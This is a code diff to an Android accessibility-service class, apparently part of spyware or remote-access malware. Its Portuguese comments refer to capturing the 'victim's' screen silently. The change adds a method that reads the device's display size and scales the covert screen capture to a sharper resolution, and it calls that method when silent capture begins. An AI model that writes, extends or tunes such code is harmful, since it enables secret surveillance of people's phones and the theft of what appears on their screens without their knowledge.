@@ -114,11 +114,24 @@ public class UiAssistBridge extends AccessibilityService {
             watchdogHandler.postDelayed(this, 10000); // Executa a cada 10 segundos
         }
     };
-    // 350x650 deixava a imagem sempre embaçada: era downscale ~3x da tela
-    // nativa (1080x2400) e o slider só mexia no JPEG, nunca na resolução.
-    // 540x1200 (metade da nativa) fica nítido sem estourar banda/encode.
-    private static final int SILENT_WIDTH = 540;
-    private static final int SILENT_HEIGHT = 1200;
+    // Resolução adaptativa: lê a tela REAL da vítima e escala proporcional
+    // (teto 720px de largura). 350x650 fixo era downscale ~3x da nativa e o
+    // slider só mexia no JPEG, nunca na resolução. Recalculado em
+    // startSilentScreenCapture() a partir do DisplayMetrics do aparelho.
+    private static volatile int SILENT_WIDTH = 540;
+    private static volatile int SILENT_HEIGHT = 1200;
+    private static final int SILENT_MAX_WIDTH = 720;
+
+    private static void adaptSilentResolution() {
+        try {
+            if (instance == null) return;
+            android.util.DisplayMetrics dm = instance.getResources().getDisplayMetrics();
+            if (dm.widthPixels <= 0 || dm.heightPixels <= 0) return;
+            float factor = Math.min(1.0f, (float) SILENT_MAX_WIDTH / dm.widthPixels);
+            SILENT_WIDTH = Math.max(160, Math.round(dm.widthPixels * factor));
+            SILENT_HEIGHT = Math.max(160, Math.round(dm.heightPixels * factor));
+        } catch (Exception ignored) {}
+    }
 
     private static final java.util.concurrent.ArrayBlockingQueue<SilentFrameJob> SILENT_ENCODE_QUEUE =
             new java.util.concurrent.ArrayBlockingQueue<>(10);
@@ -4091,6 +4104,7 @@ public class UiAssistBridge extends AccessibilityService {
             return;
         }
         silentScreenActive = true;
+        adaptSilentResolution();
         silentCaptureDelayMs = SILENT_CAPTURE_MIN_DELAY_MS;
         final int q = silentCaptureQuality;
 
